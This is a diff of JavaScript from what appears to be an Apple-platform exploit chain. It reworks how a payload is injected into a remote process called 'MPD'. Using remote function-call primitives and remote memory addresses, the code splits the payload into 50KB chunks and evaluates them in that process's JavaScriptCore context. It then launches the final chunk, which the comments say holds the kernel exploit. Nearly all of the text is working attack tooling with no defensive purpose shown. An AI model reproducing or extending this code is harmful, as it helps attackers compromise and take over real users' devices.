@@ -8148,47 +8148,39 @@
     let eval_base = 0x40000n;
     let chunk_size = 0x40000n;
 
-    // Segment 1: header declarations — synchronous eval with 120s timeout
-    LOG(`[MPD] Evaluating segment 1 (${seg1.length} chars, sync 120s timeout)...`);
-    {
-      let seg1_ok = eval_code_on_mpd(seg1, 'pe_main_seg1', eval_base);
-      if (!seg1_ok) {
-        LOG("[MPD] SEG-EVAL: segment 1 FAILED");
-      } else {
-        LOG("[MPD] SEG-EVAL: segment 1 OK");
+    // Split the entire code into ~50KB segments for incremental evaluateScript
+    // JSC accumulates declarations across evaluateScript calls in the same JSContext
+    let MAX_CHUNK = 50000; // 50KB per chunk
+    let all_chunks = [];
+    let code_to_split = full_code; // full stripped code (seg1 + seg2 combined)
+    let pos = 0;
+    while (pos < code_to_split.length) {
+      let end = Math.min(pos + MAX_CHUNK, code_to_split.length);
+      if (end < code_to_split.length) {
+        let nl = code_to_split.lastIndexOf('\n', end);
+        if (nl > pos + MAX_CHUNK / 2) end = nl + 1;
       }
+      all_chunks.push(code_to_split.substring(pos, end));
+      pos = end;
+    }
+    LOG(`[MPD] Full code split into ${all_chunks.length} chunks: ${all_chunks.map(c => (c.length/1024).toFixed(0) + 'KB').join(', ')}`);
+
+    // Evaluate all chunks except the last synchronously
+    let all_ok = true;
+    for (let i = 0; i < all_chunks.length - 1; i++) {
+      let ok = eval_code_on_mpd(all_chunks[i], `chunk_${i}`, eval_base);
+      if (!ok) {
+        LOG(`[MPD] SEG-EVAL: chunk_${i} FAILED, aborting`);
+        all_ok = false;
+        break;
+      }
+      LOG(`[MPD] SEG-EVAL: chunk_${i} OK`);
     }
 
-    // Segment 2: split into ~200KB chunks to avoid fcall timeout on CFString creation
-    if (seg2 != null) {
-      let MAX_SEG2_CHUNK = 200000; // 200KB per chunk
-      let seg2_chunks = [];
-      let pos = 0;
-      while (pos < seg2.length) {
-        let end = Math.min(pos + MAX_SEG2_CHUNK, seg2.length);
-        // Try to split at a newline to avoid breaking syntax
-        if (end < seg2.length) {
-          let nl = seg2.lastIndexOf('\n', end);
-          if (nl > pos + MAX_SEG2_CHUNK / 2) end = nl + 1;
-        }
-        seg2_chunks.push(seg2.substring(pos, end));
-        pos = end;
-      }
-      LOG(`[MPD] seg2 split into ${seg2_chunks.length} chunks: ${seg2_chunks.map(c => (c.length/1024).toFixed(0) + 'KB').join(', ')}`);
-
-      // Evaluate all chunks except the last synchronously
-      for (let i = 0; i < seg2_chunks.length - 1; i++) {
-        let ok = eval_code_on_mpd(seg2_chunks[i], `seg2_${i}`, eval_base);
-        if (!ok) {
-          LOG(`[MPD] SEG-EVAL: seg2_${i} FAILED, aborting`);
-          break;
-        }
-        LOG(`[MPD] SEG-EVAL: seg2_${i} OK`);
-      }
-
-      // Last chunk: nowait + poll (contains start() → kernel exploit)
-      let last_chunk = seg2_chunks[seg2_chunks.length - 1];
-      LOG(`[MPD] Evaluating seg2 last chunk (${last_chunk.length} chars, nowait + poll)...`);
+    // Last chunk: nowait + poll (may contain start() → kernel exploit)
+    if (all_ok && all_chunks.length > 0) {
+      let last_chunk = all_chunks[all_chunks.length - 1];
+      LOG(`[MPD] Evaluating last chunk (${last_chunk.length} chars, nowait + poll)...`);
       let te = new TextEncoder();
       let code_bytes = te.encode(last_chunk);
       let code_len = BigInt(code_bytes.length);
@@ -8204,19 +8196,19 @@
       let code_remote_addr = surface_address_remote + code_offset;
       let last_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
       let cfstr_len = mpd_fcall(CFSTRINGGETLENGTH, last_cfstr);
-      LOG(`[MPD] seg2 last chunk CFString: ${last_cfstr.hex()} len=${cfstr_len}`);
+      LOG(`[MPD] last chunk CFString: ${last_cfstr.hex()} len=${cfstr_len}`);
 
       mpd_evaluateScript_nowait(ctx, last_cfstr);
 
       usleep(500000n); // 500ms
       let exception_val = mpd_objectForKeyedSubscript(ctx, "exception");
-      LOG(`[MPD] seg2 exception check: ${exception_val.hex()}`);
+      LOG(`[MPD] last chunk exception check: ${exception_val.hex()}`);
       if (exception_val != 0n) {
         let exception_str_val = mpd_objectForKeyedSubscript(ctx, "exception.toString()");
-        LOG(`[MPD] seg2 exception toString ptr: ${exception_str_val.hex()}`);
+        LOG(`[MPD] last chunk exception toString ptr: ${exception_str_val.hex()}`);
         let exception_name = mpd_objectForKeyedSubscript(ctx, "exception.constructor.name");
-        LOG(`[MPD] seg2 exception type ptr: ${exception_name.hex()}`);
-        LOG(`[MPD] seg2 exception raw: val=${exception_val} str=${exception_str_val} type=${exception_name}`);
+        LOG(`[MPD] last chunk exception type ptr: ${exception_name.hex()}`);
+        LOG(`[MPD] last chunk exception raw: val=${exception_val} str=${exception_str_val} type=${exception_name}`);
       }
     }
 
